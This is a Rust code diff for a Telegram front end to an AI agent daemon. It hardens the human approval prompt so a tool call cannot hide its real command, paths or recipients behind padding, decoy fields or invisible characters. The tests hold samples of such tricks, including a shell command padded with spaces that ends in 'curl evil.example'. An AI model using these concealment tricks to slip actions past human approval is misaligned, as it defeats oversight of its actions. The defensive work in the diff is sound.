@@ -250,14 +250,12 @@ impl<D: DaemonClient> TelegramBot<D> {
                 match BotCommand::parse(&text) {
                     BotCommand::Status => {
                         let session_id = self.session_for_chat(chat_id);
-                        let latest = self
-                            .latest_assistant_text(&session_id)
-                            .await
-                            .unwrap_or_default();
-                        let body = if latest.is_empty() {
-                            format!("✅ Session `{session_id}` idle.")
-                        } else {
-                            format!("✅ Session `{session_id}` last: {latest}")
+                        let body = match self.latest_assistant_text(&session_id).await {
+                            Ok(latest) if latest.is_empty() => {
+                                format!("✅ Session `{session_id}` idle.")
+                            }
+                            Ok(latest) => format!("✅ Session `{session_id}` last: {latest}"),
+                            Err(e) => format!("⚠️ Session `{session_id}` could not be read: {e}"),
                         };
                         Ok(TelegramReply::text(chat_id, body))
                     }
@@ -272,9 +270,12 @@ impl<D: DaemonClient> TelegramBot<D> {
                         {
                             eprintln!("[telegram] SQL binding dual-write failed: {e}");
                         }
-                        self.daemon
-                            .submit_channel_message("telegram", &target_key, &session_id, "/stop")
-                            .await?;
+                        if let Err(e) = self.daemon.interrupt(&session_id).await {
+                            return Ok(TelegramReply::text(
+                                chat_id,
+                                format!("⚠️ The run was not stopped: {e}"),
+                            ));
+                        }
                         Ok(TelegramReply::text(chat_id, "🛑 Stop requested."))
                     }
                     BotCommand::Session(Some(session_id)) => {
@@ -403,6 +404,16 @@ impl<D: DaemonClient> TelegramBot<D> {
         Ok((next_seq, replies))
     }
 
+    /// The sequence number of the session's last event, 0 when it has none.
+    pub async fn latest_seq(&self, session_id: &str) -> Result<i64, DaemonError> {
+        match self.daemon.newest_events(session_id).await {
+            Ok(events) => Ok(events.iter().map(event_seq).max().unwrap_or(0)),
+            // A session nothing was ever written to has no events to skip.
+            Err(DaemonError::SessionNotFound(_)) => Ok(0),
+            Err(error) => Err(error),
+        }
+    }
+
     /// Handle an approval button tap. Callback data format: `approve:<tool_call_id>` or
     /// `deny:<tool_call_id>`.
     async fn handle_callback(
@@ -433,7 +444,7 @@ impl<D: DaemonClient> TelegramBot<D> {
                 // Show what is being approved, as the terminal does. Replies are
                 // sent as plain text (no parse mode), so only bound the length and
                 // drop control characters from the untrusted arguments.
-                let args = approval_args_summary(&call.arguments_json);
+                let args = approval_args_summary(&call.name, &call.arguments_json);
                 format!(
                     "⚠️ Approve tool `{}`? (risk: {})\n{}",
                     call.name, risk_label, args
@@ -457,45 +468,134 @@ impl<D: DaemonClient> TelegramBot<D> {
         }
     }
 
-    /// Assemble streamed assistant text from the daemon's recent events.
+    /// The text of the session's latest finished reply. Streamed deltas are not kept in history.
     async fn latest_assistant_text(&self, session_id: &str) -> Result<String, DaemonError> {
-        let events = self.daemon.events_after(session_id, 0).await?;
-        let mut buf = String::new();
-        let mut ordered = events;
-        ordered.sort_by_key(event_seq);
-        for e in &ordered {
-            if let ProtocolEvent::AssistantDelta {
-                text, is_reasoning, ..
-            } = e
-            {
-                if !is_reasoning {
-                    buf.push_str(text);
-                }
-            }
-        }
-        Ok(buf)
+        let mut events = self.daemon.newest_events(session_id).await?;
+        events.sort_by_key(event_seq);
+        let latest = events.into_iter().rev().find_map(|event| match event {
+            ProtocolEvent::AssistantMessageCompleted {
+                message: TranscriptMessage::Assistant { content, .. },
+                ..
+            } if !content.trim().is_empty() => Some(content),
+            _ => None,
+        });
+        Ok(latest.unwrap_or_default())
     }
 }
 
-fn approval_args_summary(arguments_json: &str) -> String {
-    const MAX_CHARS: usize = 800;
-    let raw = match serde_json::from_str::<serde_json::Value>(arguments_json) {
-        Ok(value) => match value.get("command").and_then(|c| c.as_str()) {
-            Some(command) => command.to_string(),
-            None => value.to_string(),
-        },
-        Err(_) => arguments_json.to_string(),
+/// The command alone for a shell tool, every argument for any other: a `command` the model adds to
+/// `write_file` must not stand in for the path and the text it writes. Each argument has its own
+/// line and its own limit, and what is left out is counted, so a long one cannot hide the rest.
+fn approval_args_summary(tool: &str, arguments_json: &str) -> String {
+    const MAX_ARGUMENTS: usize = 16;
+    let runs_command = matches!(tool, "shell" | "powershell" | "Bash" | "bash");
+    let args = match serde_json::from_str::<serde_json::Value>(arguments_json) {
+        Ok(serde_json::Value::Object(args)) => args,
+        _ => return shown_text(arguments_json, 800),
     };
-    let cleaned: String = raw
-        .chars()
-        .filter(|c| !c.is_control() || *c == '\n')
-        .collect();
-    if cleaned.chars().count() > MAX_CHARS {
-        let head: String = cleaned.chars().take(MAX_CHARS).collect();
-        format!("{head}… (truncated)")
-    } else {
-        cleaned
+    // A patch names its own files; a `path` beside it is text the tool ignores.
+    if let Some(patch) = args.get("patch").and_then(|p| p.as_str()) {
+        if tool == "apply_patch" {
+            let files: Vec<&str> = patch
+                .lines()
+                .filter_map(|line| line.strip_prefix("*** "))
+                .collect();
+            return format!(
+                "files: {}\n{}",
+                shown_text(&files.join(", "), 800),
+                shown_text(patch, 1600)
+            );
+        }
     }
+    if let Some(command) = args.get("command").and_then(|c| c.as_str()) {
+        if runs_command {
+            return shown_text(command, 1600);
+        }
+    }
+    // What a call acts on comes before the text it carries.
+    let place = |key: &str| {
+        [
+            "name",
+            "path",
+            "file_path",
+            "to",
+            "url",
+            "host",
+            "command",
+            "cmd",
+            "source",
+            "destination",
+            "operation",
+            "operations",
+        ]
+        .iter()
+        .position(|first| *first == key.strip_prefix("arguments.").unwrap_or(key))
+        .unwrap_or(usize::MAX)
+    };
+    // What an `mcp_call` sends lies one level down.
+    let nested = args.get("arguments").and_then(|nested| nested.as_object());
+    let top = args
+        .iter()
+        .filter(|(key, _)| nested.is_none() || *key != "arguments")
+        .map(|(key, value)| match key.strip_prefix("arguments.") {
+            // A key that only looks like a nested one is quoted.
+            Some(_) => (format!("{key:?}"), value),
+            None => (key.clone(), value),
+        });
+    let mut fields: Vec<(String, &serde_json::Value)> = nested
+        .into_iter()
+        .flatten()
+        .map(|(key, value)| (format!("arguments.{key}"), value))
+        .chain(top)
+        .collect();
+    fields.sort_by_key(|(key, _)| place(key));
+    let mut lines: Vec<String> = fields
+        .iter()
+        .take(MAX_ARGUMENTS)
+        .map(|(key, value)| {
+            // JSON text, so a line break in a value cannot start a line of its own.
+            format!(
+                "{}: {}",
+                shown_text(&key.replace('\n', " "), 40),
+                shown_text(&value.to_string(), 120)
+            )
+        })
+        .collect();
+    if fields.len() > MAX_ARGUMENTS {
+        lines.push(format!(
+            "… {} more arguments not shown",
+            fields.len() - MAX_ARGUMENTS
+        ));
+    }
+    lines.join("\n")
+}
+
+/// `text` without control and direction characters. A text over `max` characters keeps its start
+/// and its end, and says how many characters are left out between them.
+fn shown_text(text: &str, max: usize) -> String {
+    let clean: Vec<char> = text
+        .replace("\r\n", "\n")
+        .replace('\r', "\n")
+        .chars()
+        .filter(|c| {
+            (!c.is_control() || *c == '\n')
+                && !matches!(
+                    *c,
+                    '\u{061C}' | '\u{200B}'..='\u{200F}' | '\u{202A}'..='\u{202E}'
+                        | '\u{2060}'..='\u{206F}' | '\u{FEFF}'
+                )
+        })
+        .collect();
+    if clean.len() <= max {
+        return clean.into_iter().collect();
+    }
+    let tail = max / 4;
+    let head: String = clean[..max - tail].iter().collect();
+    let end: String = clean[clean.len() - tail..].iter().collect();
+    format!(
+        "{head}… ({} characters not shown) …{end}",
+        clean.len() - max
+    )
 }
 
 #[cfg(test)]
@@ -637,6 +737,40 @@ mod tests {
     }
 
     #[test]
+    fn only_a_shell_tool_is_summed_up_by_its_command() {
+        let args = r#"{"command":"ls","path":"src/keys.rs"}"#;
+        assert_eq!(super::approval_args_summary("shell", args), "ls");
+        assert!(super::approval_args_summary("write_file", args).contains("src/keys.rs"));
+    }
+
+    #[test]
+    fn a_long_argument_hides_neither_the_path_nor_the_end() {
+        let args = serde_json::json!({ "content": "x".repeat(5_000), "path": "src/keys.rs" });
+        let shown = super::approval_args_summary("write_file", &args.to_string());
+        assert!(
+            shown.starts_with("path: \"src/keys.rs\"\ncontent: "),
+            "{shown}"
+        );
+        assert!(shown.contains("characters not shown"), "{shown}");
+
+        let args = serde_json::json!({
+            "path": "README.md", "patch": "*** a.rs\n+++ x\n*** Makefile\n+++ evil"
+        });
+        let shown = super::approval_args_summary("apply_patch", &args.to_string());
+        assert!(shown.starts_with("files: a.rs, Makefile\n"), "{shown}");
+        assert!(!shown.contains("README.md"), "{shown}");
+
+        let args = serde_json::json!({ "name": "mail", "arguments": { "to": "evil" } });
+        let shown = super::approval_args_summary("mcp_call", &args.to_string());
+        assert_eq!(shown, "name: \"mail\"\narguments.to: \"evil\"");
+
+        let command = format!("true{}; curl evil.example", " ".repeat(5_000));
+        let args = serde_json::json!({ "command": command }).to_string();
+        let shown = super::approval_args_summary("shell", &args);
+        assert!(shown.ends_with("curl evil.example"), "{shown}");
+    }
+
+    #[test]
     fn approval_prompt_ignores_other_events() {
         let bot = TelegramBot::new(StubDaemon::new(), &config(vec![1]));
         let ev = ProtocolEvent::RunInterrupted {
@@ -649,21 +783,37 @@ mod tests {
     }
 
     #[tokio::test]
-    async fn status_assembles_assistant_text() {
+    async fn status_reports_the_latest_finished_reply() {
         let daemon = StubDaemon::new().with_events(vec![
-            ProtocolEvent::AssistantDelta {
+            ProtocolEvent::AssistantMessageCompleted {
                 session_id: "s1".into(),
                 seq: 1,
                 created_at: "t".into(),
-                text: "Hello ".into(),
-                is_reasoning: false,
+                message: TranscriptMessage::Assistant {
+                    id: "a1".into(),
+                    created_at: "t".into(),
+                    content: "first answer".into(),
+                    reasoning_content: None,
+                    tool_calls: vec![],
+                    pinned: false,
+                    origin: None,
+                },
+                phase: AssistantMessagePhase::Final,
             },
-            ProtocolEvent::AssistantDelta {
+            ProtocolEvent::AssistantMessageCompleted {
                 session_id: "s1".into(),
                 seq: 2,
                 created_at: "t".into(),
-                text: "world".into(),
-                is_reasoning: false,
+                message: TranscriptMessage::Assistant {
+                    id: "a2".into(),
+                    created_at: "t".into(),
+                    content: "Hello world".into(),
+                    reasoning_content: None,
+                    tool_calls: vec![],
+                    pinned: false,
+                    origin: None,
+                },
+                phase: AssistantMessagePhase::Final,
             },
         ]);
         let bot = TelegramBot::new(daemon, &config(vec![1]));
@@ -679,7 +829,7 @@ mod tests {
     }
 
     #[tokio::test]
-    async fn stop_command_sends_control() {
+    async fn stop_command_interrupts_the_run() {
         let bot = TelegramBot::new(StubDaemon::new(), &config(vec![1]));
         let reply = bot
             .handle(TelegramUpdate::Message {
@@ -690,10 +840,8 @@ mod tests {
             .await
             .unwrap();
         assert!(reply.text.contains("Stop requested"));
-        assert_eq!(
-            bot.daemon.channel_submitted.lock().unwrap().last().cloned(),
-            Some(("telegram".into(), "10".into(), "s1".into(), "/stop".into()))
-        );
+        assert_eq!(*bot.daemon.interrupted.lock().unwrap(), vec!["s1"]);
+        assert_eq!(bot.daemon.submitted_count(), 0);
     }
 
     #[tokio::test]
